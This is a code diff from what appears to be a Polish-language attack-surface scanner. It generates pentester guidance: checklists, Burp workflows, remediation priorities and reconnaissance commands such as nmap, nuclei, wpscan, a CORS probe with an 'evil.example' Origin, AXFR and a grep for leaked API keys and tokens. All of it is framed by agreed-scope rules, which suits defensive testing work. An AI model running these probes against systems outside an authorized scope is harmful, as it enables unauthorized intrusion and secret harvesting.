-  if ((f.httpMethods || []).some(m => ["PUT", "DELETE", "TRACE", "CONNECT"].includes(m))) web.push(`Pentester (metody HTTP: ${(f.httpMethods || []).join(", ")}): ryzykowne metody sprawdź w Burp Repeaterze na spokojnym zasobie (OPTIONS jako odczyt; PUT/DELETE tylko w RoE) i porównaj ze statusem GET.`);
+  if ((f.httpMethods || []).some(m => ["PUT", "DELETE", "TRACE", "CONNECT"].includes(m))) web.push(`Pentester (metody HTTP: ${(f.httpMethods || []).join(", ")}): ryzykowne metody sprawdź w Burp Repeaterze na spokojnym zasobie (OPTIONS jako odczyt; PUT/DELETE tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)) i porównaj ze statusem GET.`);
   if (f.cookieIssues?.length) web.push("Pentester (cookies): dla cookies sesyjnych sprawdź komplet flag Secure + HttpOnly + SameSite oraz rotację wartości po wylogowaniu/zalogowaniu (Burp: porównaj przed/po).");
   try { if (f.httpFinalUrl && f.hostname && new URL(f.httpFinalUrl).hostname !== f.hostname.toLowerCase()) web.push(`Pentester (przekierowanie między hostami): cel kończy na ${new URL(f.httpFinalUrl).hostname} zamiast ${f.hostname} — potwierdź, czy to oczekiwana migracja/CDN, i obejmij oba hosty zakresem Burpa.`); } catch {}
   if (f.pageInfo?.metaRefresh) web.push(`Pentester (meta refresh: ${f.pageInfo.metaRefresh}): sprawdź cel przekierowania — parametr url/next/return bywa podatny na open redirect (test w Burpie na własnych danych).`);
   if (f.httpRedirects?.length) web.push(`Łańcuch przekierowań HTTP: ${f.httpRedirects.join(" · ")} — każdy hop zweryfikuj jako oczekiwany cel (inaczej: możliwy open redirect / stara migracja).`);
   try { if (f.pageInfo?.canonical && f.hostname && new URL(f.pageInfo.canonical).hostname !== f.hostname.toLowerCase()) web.push(`Pentester (kanoniczny URL na innym hoście: ${f.pageInfo.canonical}): sprawdź spójność migracji/duplikacji treści i obejmij oba hosty zakresem.`); } catch {}
+  {
+    const checks: string[] = [];
+    checks.push("Checklista web dla pentestera (kolejność): 1) potwierdź nagłówki i cookies na żywo (curl -skI) — porównaj z tą kartą; 2) przejdź aplikację w Burpie ręcznie (Scope → HTTP history → Site map), w tym logowanie, wylogowanie, rejestrację i reset hasła; 3) sprawdź autoryzację endpointów z JS (Autorize, sesja A vs B, IDOR); 4) przetestuj formularze: CSRF, walidacja serwerowa, komunikaty błędów bez enumeracji, rate-limit; 5) przeanalizuj JS i source mapy (endpointy, sekrety, biblioteki z wersją); 6) dopiero potem wstrzyknięcia (XSS/SQLi/SSTI/SSRF) — po jednym parametrze, z payloadem 1:1 z PoC i zapisem odpowiedzi.");
+    web.push(checks.join("\n"));
+  }
   add("Aplikacja webowa", web.join("\n"));
 
   const dns: string[] = [];
@@ -10707,7 +10945,7 @@ function buildAttackSurface(f: Facts): Card | null {
       if (baseT) termCmds.push(`DNS domeny: dig +short MX ${baseT} · dig +short TXT ${baseT} · dig +short NS ${baseT}`);
       termCmds.push(`HTTP tytuł strony: curl -sk https://${hostT}/ | grep -io '<title>[^<]*'`);
       termCmds.push(`Robots/well-known: curl -sk https://${hostT}/robots.txt · curl -sk https://${hostT}/.well-known/security.txt`);
-      if ((f.openPorts || []).length) termCmds.push(`Szybki pełny skan portów (tylko RoE): nmap -Pn -p- --open --min-rate 1000 ${hostT}`);
+      if ((f.openPorts || []).length) termCmds.push(`Szybki pełny skan portów (tylko uzgodniony zakres testu (Rules of Engagement, czyli RoE)): nmap -Pn -p- --open --min-rate 1000 ${hostT}`);
     }
     if ((f.openPorts || []).includes(5432) || (f.portDetails || []).some(p9 => p9.port === 5432)) termCmds.push(`PostgreSQL wersja: nmap -sV -Pn -p 5432 ${hostT} — porównaj z progami CVE z sekcji Podatności (starsze CVE mają tam graniczne wersje poprawek)`);
     if ((f.openPorts || []).includes(3306)) termCmds.push(`MySQL wersja: nmap -sV -Pn -p 3306 ${hostT} · mysql -h ${hostT} -P 3306 -e "SELECT VERSION()" (bez hasła zobaczysz tylko błąd logowania z wersją serwera — nie zgaduj haseł)`);
@@ -10716,9 +10954,24 @@ function buildAttackSurface(f: Facts): Card | null {
     if ((f.openPorts || []).includes(1433)) termCmds.push(`MSSQL wersja: nmap -sV -Pn -p 1433 ${hostT} · sqlcmd -S ${hostT},1433 -Q "SELECT @@VERSION" -l 5 (błąd logowania też pokazuje wersję — nie zgaduj haseł)`);
     if ((f.openPorts || []).includes(5984)) termCmds.push(`CouchDB: curl -s http://${hostT}:5984/ (wersja/uuid bez logowania; nie pobieraj baz danych)`);
     if ((f.openPorts || []).includes(9200)) termCmds.push(`Elasticsearch: curl -sk http://${hostT}:9200/ (info o klastrze bez logowania = wyciek; nie pobieraj indeksów)`);
-    if ((f.openPorts || []).includes(8086)) termCmds.push(`InfluxDB: curl -s http://${hostT}:8086/ping (nagłówek X-Influxdb-Version z wersją; zapytania tylko w RoE)`);
+    if ((f.openPorts || []).includes(8086)) termCmds.push(`InfluxDB: curl -s http://${hostT}:8086/ping (nagłówek X-Influxdb-Version z wersją; zapytania tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE))`);
     if ((f.openPorts || []).includes(7474)) termCmds.push(`Neo4j: curl -sk https://${hostT}:7474/ (discovery JSON bez logowania = wyciek informacji o usłudze)`);
     if ((f.openPorts || []).includes(9042)) termCmds.push(`Cassandra wersja: cqlsh -h ${hostT} -e "SELECT release_version FROM system.local" (błąd uwierzytelnienia też pokazuje wersję — nie zgaduj haseł)`);
+    if (f.httpFinalUrl || f.webUrls?.length) {
+      const baseU = f.httpFinalUrl || `https://${hostT}/`;
+      termCmds.push(`Mapa aplikacji (crawl JS, tylko w uzgodnionym zakresie testu): katana -u ${baseU} -js-crawl -depth 2 -rate-limit 10 -silent`);
+      termCmds.push(`Fingerprint technologii: whatweb -a 1 ${baseU} · nuclei -u ${baseU} -tags exposure,tech -rl 10 -silent (nieinwazyjne szablony)`);
+      termCmds.push(`Metody HTTP i nagłówki bezpieczeństwa: curl -sk -X OPTIONS -i ${baseU} | head -30 · curl -skI ${baseU} | grep -iE 'server|x-powered-by|content-security-policy|strict-transport-security|referrer-policy|permissions-policy'`);
+      termCmds.push(`Cookies i przekierowania: curl -skIL ${baseU} | grep -iE '^HTTP/|^location:|^set-cookie:'`);
+    }
+    if (f.corsIssues?.length) termCmds.push(`CORS z credentials: curl -skI -H "Origin: https://evil.example" ${f.httpFinalUrl || `https://${hostT}/`} | grep -iE 'access-control-allow-(origin|credentials)'`);
+    if (f.htmlSecrets?.length) termCmds.push(`Sekrety w JS/HTML (zredaguj wynik w raporcie): curl -sk ${f.httpFinalUrl || `https://${hostT}/`} | grep -oiE '(api[_-]?key|token|secret|password)["'\'']?\s*[:=]\s*["'\'']?[A-Za-z0-9._-]{8,}' | head`);
+    if (f.pageInfo?.sourceMaps?.length) termCmds.push(`Source mapy: curl -sk ${f.httpFinalUrl || `https://${hostT}/`} | grep -oE 'sourceMappingURL=[^ ]+' | head · pobierz .map i przeszukaj: grep -iE 'api|secret|token|endpoint'`);
+    if (f.tlsLatest || f.httpFinalUrl) termCmds.push(`TLS szczegóły: echo | openssl s_client -connect ${hostT}:443 -servername ${hostT} 2>/dev/null | openssl x509 -noout -subject -issuer -dates -ext subjectAltName · (opcjonalnie) sslscan ${hostT}:443`);
+    if (f.nameservers?.length) termCmds.push(`DNS pełny zestaw: dig +short NS ${f.baseDomain || hostT} · dig +short AAAA ${hostT} · dig +short TXT ${hostT} · dig +short CAA ${f.baseDomain || hostT} · dig +short SOA ${f.baseDomain || hostT}`);
+    if (f.mxRecords?.length) termCmds.push(`Poczta na żywo: dig +short MX ${f.baseDomain || hostT} · dig +short TXT ${f.baseDomain || hostT} | grep -i spf · dig +short TXT _dmarc.${f.baseDomain || hostT}`);
+    if (f.takeoverDetails?.some(d => d.state === "dangling" || d.state === "confirmed")) termCmds.push(`Takeover — łańcuch CNAME: dig +short CNAME <subdomena> · dig +short A <subdomena> · curl -skI https://<subdomena>/ (porównaj z usługą hostingową)`);
+    if (f.wpChecks?.length || (f.technologies || []).some(t => /wordpress/i.test(t.name))) termCmds.push(`WordPress: curl -sk ${f.httpFinalUrl || `https://${hostT}/`}/wp-json/wp/v2/users · curl -skI ${f.httpFinalUrl || `https://${hostT}/`}/xmlrpc.php · wpscan --url ${f.httpFinalUrl || `https://${hostT}/`} --enumerate vp,vt,u --plugins-detection mixed`);
     if (termCmds.length) add("⌨️ Komendy terminalowe (curl/dig/openssl/nmap)", termCmds.join("\n") + "\nWykonuj tylko w zatwierdzonym zakresie; kolejność: odczyt (banner/nagłówki/cert) → potwierdzenie wersji → dopiero testy z PoC.");
   }
   const burp: string[] = [];
@@ -10735,12 +10988,12 @@ function buildAttackSurface(f: Facts): Card | null {
   if (f.htmlSecrets?.length) burp.push("11. Sekrety z HTML: przeszukaj HTTP history po fragmencie sekretu (filtr), aby zobaczyć, które odpowiedzi go ujawniają; prawdziwy klucz rotuj natychmiast — Burp służy tylko do korelacji, nie do używania cudzego klucza.");
   if (f.sriIssues?.length) burp.push(`12. SRI: hosty bez integrity (${f.sriIssues.slice(0, 6).join(", ")}) — w Site map sprawdź te skrypty; przy ich podmianie przeglądarka wykona dowolny JS, więc traktuj priorytetowo.`);
   if (f.pageInfo?.endpoints?.length) burp.push("Blind/OOB: Burp Collaborator — dla parametrów URL/plik/host w endpointach użyj adresu Collaborator jako wartości; callback DNS/HTTP potwierdzi SSRF/XXE/blind injection bez zgadywania odpowiedzi.");
-  if (f.pageInfo?.endpoints?.length || f.cookieIssues?.length) burp.push("Autoryzacja/tokeny: zaloguj się dwoma kontami testowymi (jeśli RoE pozwala); w Repeaterze podmieniaj token/cookie użytkownika A na żądania B i odwrotnie (IDOR/BOLA) — porównaj status i dane. Bez drugiego konta ogranicz się do usunięcia tokenu (test wymuszenia uwierzytelnienia).");
+  if (f.pageInfo?.endpoints?.length || f.cookieIssues?.length) burp.push("Autoryzacja/tokeny: zaloguj się dwoma kontami testowymi (jeśli uzgodniony zakres testu (Rules of Engagement, czyli RoE) pozwala); w Repeaterze podmieniaj token/cookie użytkownika A na żądania B i odwrotnie (IDOR/BOLA) — porównaj status i dane. Bez drugiego konta ogranicz się do usunięcia tokenu (test wymuszenia uwierzytelnienia).");
   if (f.corsIssues?.length) burp.push(`Szablon testu CORS (wklej Raw do Repeatera, zamień ścieżkę na prawdziwy endpoint):\nGET / HTTP/1.1\nHost: ${f.hostname || f.ip || "<host>"}\nOrigin: https://evil.example\nConnection: close\n\nWynik podatny: Access-Control-Allow-Origin: https://evil.example oraz Access-Control-Allow-Credentials: true`);
   if (f.httpMethods && f.httpMethods.length > 1) burp.push(`Szablon testu metod (Repeater, spokojny endpoint):\nOPTIONS / HTTP/1.1\nHost: ${f.hostname || f.ip || "<host>"}\nConnection: close\n\nPorównaj nagłówek Allow ze stanem dla GET; TRACE/PUT/DELETE testuj tylko w zatwierdzonym zakresie.`);
   if (Object.values(f.exploitPoCs || {}).some(ls => ls.some(l => l.source.startsWith("Metasploit")))) burp.push("Moduły MSF z sekcji „Podatności i exploity”: w msfconsole wykonaj `use <moduł>` z dopisku przy linku, `set RHOSTS <cel>`, `check`; opcjonalnie skieruj ruch modułu przez proxy Burpa (opcje proxy w module) i podejrzyj dokładne żądania w Proxy → HTTP history jako dowód.");
   if (Object.values(f.exploitPoCs || {}).some(ls => ls.some(l => l.source.startsWith("Exploit-DB")))) burp.push("Exploit-DB (bezpośrednie wpisy): otwórz wpis, skopiuj body/parametry payloadu do Burp Repeatera dokładnie jak w PoC; Intruder (Sniper) tylko na parametrze wskazanym w PoC i z małą listą — najpierw lab/staging, potem nieinwazyjny dowód.");
-  burp.push("Słownik Burpa po ludzku: Proxy = podgląd i przechwycenie ruchu między przeglądarką a celem; Intercept = zatrzymanie żądania do edycji przed wysłaniem; Repeater = ręczne wysyłanie jednego żądania po zmianie (np. payloadu z PoC); Intruder = seria żądań z listy (używaj tylko małych list payloadów z PoC i tylko w RoE); Collaborator = detektor wywołań zwrotnych dla błędów niewidocznych w odpowiedzi (SSRF/XXE); Site map = mapa odkrytych URL-i celu.");
+  burp.push("Słownik Burpa po ludzku: Proxy = podgląd i przechwycenie ruchu między przeglądarką a celem; Intercept = zatrzymanie żądania do edycji przed wysłaniem; Repeater = ręczne wysyłanie jednego żądania po zmianie (np. payloadu z PoC); Intruder = seria żądań z listy (używaj tylko małych list payloadów z PoC i tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)); Collaborator = detektor wywołań zwrotnych dla błędów niewidocznych w odpowiedzi (SSRF/XXE); Site map = mapa odkrytych URL-i celu.");
   burp.push("Kolejność w Burpie krok po kroku: 1) ustaw Scope na cel, 2) przejrzyj Site map/HTTP history z tego skanowania, 3) jedno żądanie w Repeaterze z payloadem z PoC, 4) Intruder tylko po potwierdzeniu podatnego parametru w Repeaterze, 5) Collaborator tylko dla podejrzanych wywołań zwrotnych, 6) Save items jako dowód po każdym potwierdzonym ustaleniu.");
   burp.push("Workspace i zapis: utwórz osobny projekt Burpa dla tego celu, oznaczaj żądania kolorami (czerwony = potwierdzona podatność, żółty = hipoteza do sprawdzenia, zielony = czysty odczyt), a po każdej sesji zapisuj Save items razem z komendą z terminala, która wywołała ruch.");
   burp.push("Bazy danych a Burp: Burp dotyczy HTTP(S) — dla baz (PostgreSQL/MySQL/Redis/Mongo/Elastic) nie ma testów w Repeaterze; tamtejszy dowód to banner/wersja (nmap -sV) i wynik logowania własnym kontem testowym z terminala, zapisane jak komenda + czas + wynik.");
@@ -10777,7 +11030,7 @@ function buildAttackSurface(f: Facts): Card | null {
     { const dbEvPorts = (f.openPorts || []).filter(p9 => [3306, 5432, 6379, 27017, 9200, 1433, 1521, 5984, 9042, 8086, 7474].includes(p9)); const dbVers = (f.portDetails || []).filter(p9 => dbEvPorts.includes(p9.port) && p9.version).map(p9 => `${p9.port}: ${p9.product || p9.service} ${p9.version}`); if (dbEvPorts.length) ev.push(`Bazy danych na publicznych portach: ${dbEvPorts.join(", ")}${dbVers.length ? ` · wersje z bannera: ${dbVers.join("; ")} (porównaj z progami CVE)` : ""} — zapisz: banner/wersja per port (nmap -sV) i czy wymagają uwierzytelnienia`); }
     if (dmarcPolicyWeak(f)) ev.push(`DMARC (${f.dmarcTestMode ? "tryb testowy t=y" : f.dmarcPolicy || "brak"}) — zapisz: dig +short TXT _dmarc.${f.baseDomain || f.hostname || "<domena>"}`);
     if (f.mainCname) ev.push(`CNAME celu: ${f.mainCname} — zapisz: dig +short CNAME <host>`);
-    if (ev.length) add("🧾 Dowody (evidence) — kluczowe obserwacje", ev.map(line => `• ${line}`).join("\n") + "\nZałącz zrzuty/odpowiedzi z kart źródłowych jako dowody w raporcie końcowym.");
+    if (ev.length) add("🧾 Dowody (evidence) — kluczowe obserwacje", ev.map(line => `• ${line}`).join("\n") + "\nZałącz zrzuty/odpowiedzi z kart źródłowych jako dowody w raporcie końcowym.\n\nSzablon wpisu dowodu (kopiuj do raportu dla każdego ustalenia):\n• ID: [EV-01] · Ustalenie: [krótki tytuł] · Wpływ: [krytyczny/wysoki/średni/niski]\n  Źródło danych: [pasywne: karta/źródło] → Potwierdzenie na żywo: [narzędzie + komenda/żądanie]\n  Czas: [data godzina UTC] · Konto/test: [konto testowe lub „bez uwierzytelnienia”]\n  Wynik (zredagowany): [status, nagłówek, fragment odpowiedzi, banner wersji]\n  Wniosek: [dlaczego to podatność / co potwierdza] · Rekomendacja: [numer z sekcji rekomendacji]\n  Załącznik: [plik nmap/whatweb/curl, zrzut Repeatera, callback Collaboratora]");
   }
   {
     const fix: string[] = [];
@@ -10802,22 +11055,32 @@ function buildAttackSurface(f: Facts): Card | null {
     if (f.pageInfo?.sourceMaps?.length) fix.push("Source mapy: wyłącz ich publikację na produkcji (budowanie bez sourcemap albo wysyłanie map tylko na serwer błędów) — mapa ujawnia kod źródłowy aplikacji.");
     if (f.httpRedirects?.length) fix.push("Przekierowania: udokumentuj każdy hop (cel końcowy ma być oczekiwany); zbędne łańcuchy (wiele 301 pod rząd) skróć do jednego przekierowania na ostateczny adres HTTPS.");
     if ((f.openPorts || []).some(p9 => [3306, 5432, 6379, 27017, 9200, 1433, 1521, 5984, 9042, 8086, 7474].includes(p9))) fix.push("Bazy danych: zamknij porty baz danych przed internetem (dostęp tylko z sieci aplikacji/VPN/bastionu), włącz uwierzytelnianie i TLS; publiczna baza bez uwierzytelnienia = natychmiastowa eskalacja.");
-    if (fix.length) add("🛠️ Rekomendacje naprawcze (dla właściciela systemu)", fix.map((line, idx) => `${idx + 1}. ${line}`).join("\n"));
+    if (fix.length) {
+      const sla = [
+        "Priorytety i sugerowane terminy (do uzgodnienia z właścicielem):",
+        "• P0 — natychmiast (24–72 h): potwierdzony takeover/dangling, CISA KEV, ujawnione sekrety/klucze, otwarta baza/API bez uwierzytelnienia, krytyczne CVE z PoC.",
+        "• P1 — pilnie (7–14 dni): CVE CVSS ≥ 9 lub wysokie EPSS, publiczne panele administracyjne, AXFR, wersje po EOL, wrażliwe ścieżki (.env/.git/backup).",
+        "• P2 — planowo (30 dni): nagłówki bezpieczeństwa, CORS/cookies, brak SRI/mixed content, DMARC/SPF/CAA, source mapy, ujawnienia wersji.",
+        "• P3 — utrzymanie (kwartalnie): monitoring zmian (rescan i porównanie delty), porządki w subdomenach/DNS, przegląd zależności i polityki haseł.",
+        "",
+      ];
+      add("🛠️ Rekomendacje naprawcze (dla właściciela systemu)", sla.join("\n") + fix.map((line, idx) => `${idx + 1}. ${line}`).join("\n"));
+    }
   }
   const kill: string[] = [];
   const baseForDig = f.baseDomain || f.hostname || "<domena>";
   const cmdHost2 = f.hostname || (f.ip && f.ip.includes(":") ? `[${f.ip}]` : f.ip || "<host>");
   if ((f.takeoverDetails || []).some(d => d.state === "confirmed")) kill.push(`TAKEOVER POTWIERDZONY: odzyskaj zasób hostingowy lub usuń CNAME; weryfikacja: dig +short CNAME <host> · curl -sI https://${baseForDig}/ — dowód: zrzut odpowiedzi przejęcia`);
-  else if ((f.takeoverDetails || []).some(d => d.state === "dangling")) kill.push(`Dangling CNAME/NS (${takeoverCount(f)}): sprawdź, czy nazwa usługi jest wolna (dig +short <subdomena>), przejmij albo usuń rekord — to najtańsza realna droga do przejęcia hosta (działaj tylko w granicach RoE).`);
+  else if ((f.takeoverDetails || []).some(d => d.state === "dangling")) kill.push(`Dangling CNAME/NS (${takeoverCount(f)}): sprawdź, czy nazwa usługi jest wolna (dig +short <subdomena>), przejmij albo usuń rekord — to najtańsza realna droga do przejęcia hosta (działaj tylko w granicach uzgodnionego zakresu testu (Rules of Engagement, czyli RoE)).`);
   if (f.zoneTransfer?.length) kill.push(`AXFR: pełna mapa strefy — dig AXFR @<NS> ${baseForDig} · przeanalizuj rekordy wewnętrzne (SRV/TXT/dev) jako cele dalszych testów. Dowód: zapisany wynik dig AXFR.`);
   if (f.kevCves?.length) kill.push(`KEV (${f.kevCves.length}): aktywnie wykorzystywane CVE — terminal: searchsploit <CVE>; potwierdź wersję bannerem (nmap -sV -p <port> ${cmdHost2}), potem nieinwazyjny PoC w Burp Repeaterze. Dowód: banner wersji przed i po poprawce.`);
   else if (f.cveDetails?.some(c => (c.cvss || 0) >= 9)) kill.push("CVE krytyczne (CVSS ≥ 9): jak wyżej — wersja → PoC → Repeater/Intruder na parametrze z PoC.");
   if ((f.portDetails || []).some(p2 => ["critical", "high"].includes(portInfo(p2.port).risk))) kill.push(`Usługi krytyczne/wysokie: komendy w sekcji „🛠️ Komendy weryfikacji portów” — najpierw banner/wersja, potem anon. dostęp, domyślne dane i uwierzytelnianie.`);
-  if (f.openAdminPanels?.length) kill.push(`Panele admin (${f.openAdminPanels.slice(0, 5).join(", ")}): Burp Intercept logowania, polityka haseł/MFA, IP allowlist/VPN — bez brute-force bez pisemnego RoE. Dowód: strona logowania + potwierdzenie wdrożenia MFA.`);
+  if (f.openAdminPanels?.length) kill.push(`Panele admin (${f.openAdminPanels.slice(0, 5).join(", ")}): Burp Intercept logowania, polityka haseł/MFA, IP allowlist/VPN — bez brute-force bez pisemnego uzgodnionego zakresu testu (Rules of Engagement, czyli RoE). Dowód: strona logowania + potwierdzenie wdrożenia MFA.`);
   if ((f.eolStatus || []).some(e => !e.supported)) kill.push("Wersje po EOL: brak poprawek = wyższy priorytet CVE; oceń ekspozycję i migrację, koreluj z exploitami dla wersji.");
   if (f.wpChecks?.some(c => c.outdated)) kill.push("WordPress: nieaktualne wtyczki/motywy — WPScan (api token) + CVE per komponent; Burp Intruder na ?ver= do potwierdzenia wersji.");
   if (f.htmlSecrets?.length) kill.push(`Sekrety w HTML (${f.htmlSecrets.length}): korelacja w Burp HTTP history; rotacja klucza przed dalszymi testami.`);
-  if (f.pageInfo?.endpoints?.length || f.pageInfo?.forms) kill.push("Web: endpointy/formularze z JS — Burp: autoryzacja/IDOR (zmiana tokenu i ID), CSRF, walidacja; metody PUT/DELETE tylko w RoE. Dowód: żądanie i odpowiedź z Burpa dla każdego potwierdzonego przypadku.");
+  if (f.pageInfo?.endpoints?.length || f.pageInfo?.forms) kill.push("Web: endpointy/formularze z JS — Burp: autoryzacja/IDOR (zmiana tokenu i ID), CSRF, walidacja; metody PUT/DELETE tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE). Dowód: żądanie i odpowiedź z Burpa dla każdego potwierdzonego przypadku.");
   if (f.corsIssues?.length || f.cookieIssues?.length || (f.securityScore !== undefined && f.securityScore < 75)) kill.push("Hardening web: CORS (Origin w Repeaterze), flagi cookies sesyjnych, nagłówki bezpieczeństwa — kolejność po wektorach z PoC.");
   if (f.certExpired) kill.push("Wygasłe certyfikaty w CT: sprawdź daty na żywo (openssl) i odnów łańcuch TLS. Dowód: daty certyfikatu z s_client.");
   if (f.dnsblListed?.length) kill.push("Reputacja DNSBL: znajdź przyczynę w logach poczty/formularzy, usuń ją i dopiero wtedy składaj delisty. Dowód: czyste logi + potwierdzenia delisty.");
@@ -10825,10 +11088,20 @@ function buildAttackSurface(f: Facts): Card | null {
   if (f.httpRedirects?.length) kill.push("Łańcuch przekierowań: przejdź każdy hop (curl -sI) i potwierdź cel końcowy. Dowód: lista 301/302 z nagłówkami Location.");
   if ((f.openPorts || []).some(p9 => [3306, 5432, 6379, 27017, 9200, 1433, 1521, 5984, 9042, 8086, 7474].includes(p9))) kill.push("Bazy danych na publicznych portach: najpierw ustal wersję i czy wymagają hasła (banner + logowanie własnym kontem testowym). Dowód: wersja z nmap -sV i wynik próby połączenia bez danych.");
   if (f.mainCname) kill.push(`CNAME celu prowadzi do ${f.mainCname}: sprawdź własność i usługę docelową (dangling/hosting) przed testami hosta. Dowód: dig +short CNAME <host>.`);
-  if (kill.length) add("🎯 Kolejność działań pentestera (od największego wpływu)", kill.map((line, idx) => `${idx + 1}. ${line}`).join("\n"));
+  if (kill.length) {
+    const exe = [
+      "Pierwsze 30 minut na celu (praktyczny rozkład):",
+      "0–5 min: potwierdź zakres i higienę (hosty, okno, kontakt alarmowy, katalog na dowody), ustaw Scope w Burpie; sprawdź, czy dane pasywne są aktualne (curl -skI / nmap -sV na głównych portach).",
+      "5–15 min: najwyżej ocenione ryzyko z listy poniżej — banner/wersja (nmap -sV), takeover (dig CNAME), ujawnione ścieżki (Repeater), KEV/CVE (check/PoC 1:1, bez destrukcyjnych payloadów).",
+      "15–25 min: ekspozycja usług i paneli — czy wymagają uwierzytelnienia, MFA, allowlisty; zapisz banner i status odpowiedzi jako dowód; niczego nie brute-force'uj.",
+      "25–30 min: podsumuj ustalenia, oddziel fakty od hipotez, zapisz brakujące testy do dalszej pracy i zgłoś właścicielowi wszystko, co krytyczne (takeover, KEV, otwarta baza, sekret).",
+      "",
+    ];
+    add("🎯 Kolejność działań pentestera (od największego wpływu)", exe.join("\n") + kill.map((line, idx) => `${idx + 1}. ${line}`).join("\n"));
+  }
   add("🧰 Arsenał Kali Linux — narzędzia, komendy i opisy dopasowane do tego celu (odczyt → weryfikacja wersji → PoC)", kaliArsenalHtml(f), true);
   add("🧾 Metodologia, źródła i ograniczenia", "CO ROBI SKANER (pasywnie, bez exploitowania): zbiera fakty z publicznych źródeł (Shodan InternetDB, RIPEstat/BGP, RDAP, DoH Google/Cloudflare, logi CT crt.sh/certspotter, AlienVault OTX, HackerTarget, DNSBL, NVD/CIRCL/CVE.org, endoflife.date, WordPress.org) oraz odczytuje nagłówki, HTML i certyfikaty usług webowych.\nCZEGO NIE ROBI: nie loguje się na konta, nie łamie haseł, nie wysyła payloadów exploitów i nie wykonuje ataków — sekcje PoC i narzędzi to wskazówki do ręcznej weryfikacji w uzgodnionym zakresie.\nJAK CZYTAĆ WYNIKI: pewność obserwacji (otwarty port, nagłówek, rekord DNS) jest wysoka, ale dopasowanie CVE do wersji z bannera to hipoteza — zawsze potwierdzaj wersję drugim źródłem (nmap -sV, plik readme/changelog, odpowiedź aplikacji). Dane historyczne (OTX, BGP, Wayback, CT) mogą być nieaktualne albo dotyczyć współdzielonego hostingu — traktuj je jako wskazówki do skorelowania z logami celu.\nŚWIEŻOŚĆ: wynik jest migawką z chwili skanowania; przy podejrzeniu zmiany infrastruktury przeskanuj ponownie (porównanie z poprzednim skanem pokaże deltę). Kolejność kart odzwierciedla tok pracy pentestera: najpierw fakty pasywne (ta karta), potem potwierdzenie na żywo narzędziami z arsenału, a na końcu PoC w labie/stagingu.");
-  add("⚠️ Bezpieczeństwo testów PoC (rules of engagement)", "ZASADY BEZPIECZNEJ WERYFIKACJI (RoE): 1) Zakres na piśmie: dozwolone hosty, porty, techniki i okno czasowe — poza zakresem nie testujesz niczego, także „tylko sprawdzę”. 2) Środowisko: produkcję testuj nieinwazyjnie (check, banner, odczyt), pełne PoC najpierw na kopii/stagingu; zatrzymaj test przy oznakach wpływu na produkcję. 3) Zakazy domyślne: bez DoS, bez brute-force i credential stuffing na prawdziwych kontach, bez destrukcji i ekstrakcji danych, bez zmieniania danych produkcyjnych. 4) Tempo: małe, ręczne kroki (jedna zmienna naraz), przerwa przy błędach 5xx albo wzroście obciążenia; uzgodnij kontakt alarmowy po stronie właściciela. 5) Dowody i higiena: zapisuj komendę, czas i odpowiedź dla każdego ustalenia; sekrety z testów nie trafiają do raportu wprost (tylko zredagowane). 6) Po teście: doprowadź środowisko do stanu początkowego, usuń konta testowe i zgłoś krytyczne ustalenia od razu, nie dopiero w raporcie końcowym. Przy podejrzeniu aktywnego włamania (nietypowy ruch, obce sesje) przerwij testy i od razu eskaluj do właściciela — to nie jest już zwykły test, tylko incydent. Dokumentuj komunikację (kto, kiedy, co uzgodniono) razem z dowodami. Dane osobowe znalezione w testach zgłaszaj tylko kanałem uzgodnionym z właścicielem i nie kopiuj ich do raportu wprost.");
+  add("⚠️ Bezpieczeństwo testów PoC (rules of engagement)", "ZASADY BEZPIECZNEJ WERYFIKACJI (Rules of Engagement, czyli RoE): 1) Zakres na piśmie: dozwolone hosty, porty, techniki i okno czasowe — poza zakresem nie testujesz niczego, także „tylko sprawdzę”. 2) Środowisko: produkcję testuj nieinwazyjnie (check, banner, odczyt), pełne PoC najpierw na kopii/stagingu; zatrzymaj test przy oznakach wpływu na produkcję. 3) Zakazy domyślne: bez DoS, bez brute-force i credential stuffing na prawdziwych kontach, bez destrukcji i ekstrakcji danych, bez zmieniania danych produkcyjnych. 4) Tempo: małe, ręczne kroki (jedna zmienna naraz), przerwa przy błędach 5xx albo wzroście obciążenia; uzgodnij kontakt alarmowy po stronie właściciela. 5) Dowody i higiena: zapisuj komendę, czas i odpowiedź dla każdego ustalenia; sekrety z testów nie trafiają do raportu wprost (tylko zredagowane). 6) Po teście: doprowadź środowisko do stanu początkowego, usuń konta testowe i zgłoś krytyczne ustalenia od razu, nie dopiero w raporcie końcowym. Przy podejrzeniu aktywnego włamania (nietypowy ruch, obce sesje) przerwij testy i od razu eskaluj do właściciela — to nie jest już zwykły test, tylko incydent. Dokumentuj komunikację (kto, kiedy, co uzgodniono) razem z dowodami. Dane osobowe znalezione w testach zgłaszaj tylko kanałem uzgodnionym z właścicielem i nie kopiuj ich do raportu wprost.");
   {
     const msfBlock: string[] = [];
     for (const c of f.cveDetails?.slice(0, 2) || []) {
@@ -10878,14 +11151,14 @@ function buildAttackSurface(f: Facts): Card | null {
     try { if (f.httpFinalUrl) originB = new URL(f.httpFinalUrl).origin; } catch {}
     const portsB = (f.openPorts || []).slice().sort((a, b) => a - b).join(",");
     const baseline: string[] = [
-      `1. Zakres i higiena (RoE): zapisz dozwolone hosty/porty/techniki i okno czasowe; ustaw Scope w Burpie na ${originB}${baseB !== hostB ? ` oraz ${baseB}` : ""}; przygotuj katalog na dowody (komenda + czas + output).`,
+      `1. Zakres i higiena (Rules of Engagement, czyli RoE): zapisz dozwolone hosty/porty/techniki i okno czasowe; ustaw Scope w Burpie na ${originB}${baseB !== hostB ? ` oraz ${baseB}` : ""}; przygotuj katalog na dowody (komenda + czas + output).`,
       `2. Potwierdź usługi i wersje na żywo: nmap -sV -sC -Pn -p ${portsB || "80,443"} -oN nmap-${hostB}.txt ${hostB} · whatweb -a 3 ${originB}/ · curl -skI ${originB}/ (nagłówki, przekierowania, cookies, nagłówki bezpieczeństwa).`,
       `3. DNS, poczta i TLS: dig +short A/AAAA/CNAME/MX/TXT ${hostB} · dig +short TXT _dmarc.${baseB} · dig +short CAA ${baseB} · echo | openssl s_client -connect ${hostB}:443 -servername ${hostB} 2>/dev/null | openssl x509 -noout -subject -issuer -dates -ext subjectAltName · testssl.sh --full ${hostB}:443.`,
